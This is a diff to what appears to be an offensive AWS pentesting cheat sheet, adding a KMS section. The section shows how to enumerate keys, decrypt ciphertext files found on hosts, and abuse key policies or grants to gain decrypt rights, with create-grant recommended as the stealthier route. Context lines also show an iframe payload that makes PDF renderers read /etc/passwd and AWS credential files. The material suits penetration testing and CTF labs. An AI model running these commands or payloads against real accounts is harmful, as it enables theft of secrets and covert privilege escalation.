@@ -23,6 +23,7 @@
 - [Secrets Manager](#secrets-manager)
 - [STS](#sts--temporary-credentials)
 - [DynamoDB](#dynamodb)
+- [KMS](#kms)
 - [IAM Role Chaining](#iam-role-chaining)
 
 **[Azure](#azure)**
@@ -1149,6 +1150,87 @@ aws dynamodb put-item \
 ```
 
 > If a service reads `data` from DynamoDB and passes it to a PDF renderer (wkhtmltopdf, pd4ml) — inject `<iframe src="file:///etc/passwd">` or `<iframe src="file:///root/.aws/credentials">`.
+
+---
+
+## KMS
+
+**Key Management Service** — AWS's managed key store. KMS generates and holds the key material (CMK / "KMS key") inside the service; the raw key **never leaves AWS and can never be exported**. You don't get a key — you send KMS a ciphertext and it hands back plaintext *if your IAM identity is allowed to*. That's the whole point for us: **`kms:Decrypt` on a key is equivalent to owning every secret that key protects**, without ever touching the key itself.
+
+**Why it exists in a target environment** — everything "encrypted at rest" in AWS is envelope encryption backed by KMS:
+
+| Consumer | What KMS protects |
+|---|---|
+| SSM Parameter Store | `SecureString` values (`--with-decryption` → `kms:Decrypt`) |
+| Secrets Manager | secret payloads (`KmsKeyId` field; empty = default AWS-managed key) |
+| S3 (SSE-KMS) | object bodies — `GetObject` also needs `kms:Decrypt` |
+| EBS / RDS / DynamoDB | volume & DB encryption |
+| Direct API | app-level blobs — config files, credential dumps, `*.enc` files dropped on a host |
+
+So a lone encrypted file found on a box (`servers.enc`, `backup.enc`, `config.enc`) is usually **not** crackable offline — it's a KMS ciphertext blob. The blob is useless without the key, but the key is useless to the owner without IAM, so the attack is always "find creds that can call `kms:Decrypt`", never "crack the file".
+
+### Enumerate keys
+```bash
+# keep the repeated flags in one variable — LocalStack/CTF setups need --endpoint-url
+E="--region us-east-1 --profile <profile>"
+# LocalStack: E="--region us-east-1 --profile <profile> --endpoint-url http://localhost:4566"
+
+aws kms list-keys $E
+aws kms list-aliases $E          # alias names leak purpose: alias/prod-db, alias/backups
+
+# what each key actually is — state, usage, and algorithm family
+for k in $(aws kms list-keys --query 'Keys[].KeyId' --output text $E); do
+  aws kms describe-key --key-id "$k" \
+    --query 'KeyMetadata.[KeyId,KeyState,KeyUsage,CustomerMasterKeySpec]' \
+    --output text $E
+done
+
+# who is allowed to use it — key policy is SEPARATE from IAM policy
+aws kms get-key-policy --key-id <key-id> --policy-name default --output text $E
+aws kms list-grants --key-id <key-id> $E
+```
+> Read `describe-key` output before trying anything: `KeyState` must be `Enabled` (`PendingDeletion`/`Disabled` won't decrypt), and `KeyUsage: SIGN_VERIFY` keys **cannot** decrypt at all — only `ENCRYPT_DECRYPT` can.
+> `CustomerMasterKeySpec` decides the syntax: `SYMMETRIC_DEFAULT` needs no algorithm flag; `RSA_2048` / `RSA_4096` **require** `--encryption-algorithm`.
+
+### Decrypt data
+```bash
+# symmetric key — no --encryption-algorithm, no --key-id needed (key ID is embedded in the blob)
+aws kms decrypt --ciphertext-blob fileb://secret.enc \
+  --output text --query Plaintext $E | base64 -d
+
+# asymmetric (RSA) key — both --key-id and --encryption-algorithm are mandatory
+aws kms decrypt --ciphertext-blob fileb://servers.enc \
+  --key-id <key-id> \
+  --encryption-algorithm RSAES_OAEP_SHA_256 \
+  --output text --query Plaintext $E | base64 -d
+```
+> `Plaintext` comes back **base64** — always `| base64 -d`. If the decoded result is still binary garbage starting with `1f 8b 08`, it's gzip: pipe it into `gunzip`.
+
+```bash
+# plaintext was compressed before encryption — decrypt, decode, decompress
+aws kms decrypt --ciphertext-blob fileb://servers.enc \
+  --key-id <key-id> --encryption-algorithm RSAES_OAEP_SHA_256 \
+  --output text --query Plaintext $E | base64 -d > out.gz
+file out.gz            # "gzip compressed data" confirms it
+gunzip -c out.gz 2>/dev/null
+```
+> `gunzip: trailing garbage ignored` is **not** an error — that's RSA null-padding after the gzip stream. If it printed the content, you're done; the two-step version above just silences the warning.
+> No `--key-id` given on an RSA key → `IncorrectKeyException`. Wrong `--encryption-algorithm` → `InvalidCiphertextException`. Neither means the blob is bad — loop over every `Enabled` / `ENCRYPT_DECRYPT` key from `describe-key` and retry.
+
+### Key Policy Abuse
+Unlike the rest of AWS, a KMS key has its **own resource policy** that is evaluated *in addition* to IAM — a key policy can grant a principal decrypt rights even when IAM says nothing, including **cross-account**. Always read `get-key-policy` before concluding you have no access.
+
+```bash
+# grant yourself use of the key (needs kms:PutKeyPolicy — usually admin-level)
+aws kms put-key-policy --key-id <key-id> --policy-name default --policy file://policy.json $E
+
+# quieter alternative — a grant is an additive permission, no existing policy is overwritten
+aws kms create-grant --key-id <key-id> \
+  --grantee-principal arn:aws:iam::<account>:user/<you> \
+  --operations Decrypt $E
+```
+> `create-grant` is the stealthier of the two: `put-key-policy` **replaces** the whole policy (easy to lock out the real admins and get noticed), a grant just appends.
+> Never touch `schedule-key-deletion` / `disable-key` — destroying a CMK destroys every secret, snapshot and backup under it irreversibly. Out of scope on any engagement.
 
 ---
 
